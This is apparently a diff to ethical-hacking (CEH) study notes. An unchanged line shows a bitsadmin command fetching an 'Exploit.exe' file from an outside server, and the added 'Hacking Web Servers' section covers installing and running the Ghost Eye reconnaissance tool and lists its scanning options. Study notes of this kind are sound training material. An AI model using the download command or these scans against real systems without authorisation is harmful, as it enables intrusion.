@@ -1084,3 +1084,39 @@ Open Powershell
 
 `bitsadmin /transfer Exploit.exe http://myserver.com/File.exe c:\File.exe`
 
+
+# Hacking Web Servers
+
+**Gather information.**
+
+**Ghost Eye** (https://github.com/BullsEye0/ghost_eye)
+
+Navigate to the directory of ghost_eye
+
+`pip3 install -r requirements.txt` 
+
+`python3 ghost_eye.py`
+
+[+] 1. EtherApe – Graphical Network Monitor (root)
+[+] 2. DNS Lookup
+[+] 3. Whois Lookup
+[+] 4. Nmap Port Scan
+[+] 5. HTTP Header Grabber
+[+] 6. Clickjacking Test - X-Frame-Options Header
+[+] 7. Robots.txt Scanner
+[+] 8. Cloudflare Cookie scraper
+[+] 9. Link Grabber
+[+] 10. IP Location Finder
+[+] 11. Detecting CMS with Identified Technologies
+[+] 12. Traceroute
+[+] 13. Crawler target url + Robots.txt
+[+] 14. Certificate Transparency log monitor
+
+![image](https://github.com/Dlopez86/CEH/assets/145257362/b9057f33-c836-43e0-99d7-afabe2bbf530)
+
+
+
+
+
+
+
